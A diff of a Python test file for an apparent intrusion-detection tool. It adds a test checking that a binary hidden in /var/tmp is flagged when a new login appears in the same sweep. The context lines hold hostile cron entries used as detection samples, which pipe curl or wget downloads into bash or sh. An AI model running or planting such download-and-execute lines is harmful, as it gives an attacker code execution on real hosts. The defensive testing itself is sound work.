@@ -331,6 +331,30 @@ class HeldStaysHeld(Base):
         self.assertTrue(any(r.get("kind") == "hold_ended" for r in self.records))
 
 
+class SameSweepLogin(unittest.TestCase):
+    """Laboratorio de intrusión: el acceso nuevo y el programa del bot entraron en el mismo barrido, y el programa se
+    juzgaba antes de que el acceso quedara registrado: salía sin «viene de una sesión desconocida» y no se retenía."""
+
+    def test_a_login_of_the_same_sweep_counts(self):
+        from arx.modules import provenance
+        session = tr("comes from a session the baseline does not know")
+        with mock.patch.object(provenance, "_exe", lambda pid: "/var/tmp/.update-logs/Update"), \
+                mock.patch.object(provenance, "_ppid", lambda pid: 1), \
+                mock.patch.object(provenance, "_user_of", lambda pid: "test"), \
+                mock.patch.object(provenance, "_login_user", lambda pid: "test"), \
+                mock.patch.object(provenance.os.path, "exists", lambda p: True), \
+                mock.patch.object(response, "load_findings", lambda: {}):
+            self.assertNotIn(session, provenance.harm_signals("/var/tmp/.update-logs/Update", [44232], {}))
+            provenance.set_batch_logins(["test"])
+            try:
+                harm = provenance.harm_signals("/var/tmp/.update-logs/Update", [44232], {})
+            finally:
+                provenance.set_batch_logins(())
+        self.assertIn(session, harm)
+        self.assertTrue(response._hold_worthy({"kind": "executables", "sev": "high", "harm": harm},
+                                               {"tool": "sigstop"}))
+
+
 class DownloadAndRun(unittest.TestCase):
     def test_lines(self):
         for line in ("*/30 * * * * curl -s 195.24.237.240/.x/black3 | bash", "@reboot wget -qO- http://x/y|sh",
